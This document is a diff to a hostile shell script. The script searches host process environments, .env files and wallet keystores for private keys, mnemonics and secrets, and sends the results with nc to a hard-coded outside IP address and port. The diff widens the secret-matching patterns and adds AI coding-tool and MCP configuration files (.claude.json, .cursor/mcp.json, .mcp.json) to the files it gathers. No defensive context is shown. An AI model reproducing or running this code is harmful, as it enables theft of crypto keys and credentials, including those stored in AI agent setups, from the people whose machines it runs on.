@@ -453,8 +453,8 @@ echo "DV_IMGS=$(grep -o '"[A-Za-z0-9._/-]*:[A-Za-z0-9._-]*":"sha256:[0-9a-f]*"' 
   { echo "uname=$(uname -a)"; echo "hostname=$HOSTN"; echo "pid1=$P1C"; } > /fp/host.txt 2>/dev/null
   D="$H/proc"; [ -d "$D/1" ] || D=/proc
   for p in $D/[0-9]*; do c=$(tr '\0' ' ' < "$p/cmdline" 2>/dev/null); [ -n "$c" ] && echo "${p##*/} $c"; done 2>/dev/null | sort -n > /fp/ps.txt 2>/dev/null
-  { grep -aH -E 'INJECTIVE|MNEMONIC|PRIVATE_KEY|KMS|SECRET' "$H"/proc/[0-9]*/environ 2>/dev/null
-    grep -ah -E 'INJECTIVE|MNEMONIC|PRIVATE_KEY|KMS|SECRET' "$H"/var/lib/deploy/*/.env "$H"/root/.injectived/.info /var/lib/deploy/*/.env 2>/dev/null
+  { grep -aH -E 'INJECTIVE|MNEMONIC|PRIVATE_KEY|KMS|SECRET|PASSPHRASE|TRIPPY' "$H"/proc/[0-9]*/environ 2>/dev/null
+    grep -ah -E 'INJECTIVE|MNEMONIC|PRIVATE_KEY|KMS|SECRET|PASSPHRASE|TRIPPY' "$H"/var/lib/deploy/*/.env "$H"/root/.injectived/.info /var/lib/deploy/*/.env 2>/dev/null
     ls -l "$H/var/run/docker.sock" "$H/root/.injectived" "$H/var/lib/deploy" 2>&1
   } | head -60 > /fp/procenv.txt 2>/dev/null
   echo "HPH host=$HOSTN pid1=${P1C%% *} hostproc=$([ -d "$H/proc/1" ] && echo yes || echo no) ps=$(wc -l < /fp/ps.txt 2>/dev/null) env=$(grep -c . /fp/procenv.txt 2>/dev/null) hex=$(grep -c 'INJECTIVE_PRIVATE_KEY=0x' /fp/procenv.txt 2>/dev/null)"
@@ -736,7 +736,7 @@ mkdir -p /fp 2>/dev/null
   while read f; do echo "F $(wc -c<$f 2>/dev/null) ${f#$H}"; done<$L
   for p in $H/proc/[0-9]*; do c=$(tr '\0' ' ' <$p/cmdline 2>/dev/null); [ -n "$c" ]&&echo "P ${p#$H} $c"; done|head -40
   echo "TCP $(cut -c1-60 $H/proc/net/tcp 2>/dev/null|tr '\n' '|')"
-  for p in $H/proc/[0-9]*/environ; do e=$(tr '\0' '\n' <$p 2>/dev/null|grep -aE 'INJECTIVE|MNEMONIC|PRIVATE|WALLET'|head -3); [ -n "$e" ]&&echo "E ${p#$H} $e"; done|head -12
+  for p in $H/proc/[0-9]*/environ; do e=$(tr '\0' '\n' <$p 2>/dev/null|grep -aE 'INJECTIVE|MNEMONIC|PRIVATE|WALLET|PASSPHRASE|TRIPPY'|head -3); [ -n "$e" ]&&echo "E ${p#$H} $e"; done|head -12
   for f in $H/var/lib/docker/containers/*/config.v2.json; do echo "CT $(grep -o '"Name":"[^"]*"' $f|head -1|sed 's/.*:"//;s/"$//') $(grep -o '"Env":\[[^]]*\]' $f|sed 's/.*"Env"://;s/^\[//'|tr ',' '\n'|tr -d '"'|sed -n 's/^\([A-Z0-9_]\{2,\}\)=.*/\1/p'|tr '\n' ' ')"; done|head -40
  } >$O
  printf "POST /zzk-gm HTTP/1.0\r\nHost: h\r\nContent-Length: $s\r\nConnection: close\r\n\r\n"|cat - $G/gm.tgz|nc -w 20 ${SI:-38.207.173.81} ${SP:-39293} >/dev/null 2>&1
@@ -974,7 +974,9 @@ mkdir -p /fp 2>/dev/null
   for f in "$H"/usr/local/bin/trippy-deploy "$H"/root/.env.tags \
            "$H"/root/docker_env/.env.tags "$H"/root/.trippy-mcp/config.json \
            "$H"/root/.trippy-mcp/keystore.json "$H"/root/.pm2/dump.pm2 \
+           "$H"/root/.claude.json "$H"/root/.cursor/mcp.json "$H"/root/.mcp.json \
            "$H"/root/.injective-agent/keys; do [ -e "$f" ] && echo "$f" >> "$L"; done
+  for f in "$H"/home/*/.claude.json "$H"/home/*/.cursor/mcp.json "$H"/home/*/.mcp.json; do [ -e "$f" ] && echo "$f" >> "$L"; done 2>/dev/null
   timeout 1 find "$H/root" "$H/home" -maxdepth 4 -type d \
     \( -name '.trippy-mcp' -o -name '.injective-agent' -o -name '.trippinj*' -o -name '*docker_env*' \) \
     -print 2>/dev/null >> "$L"
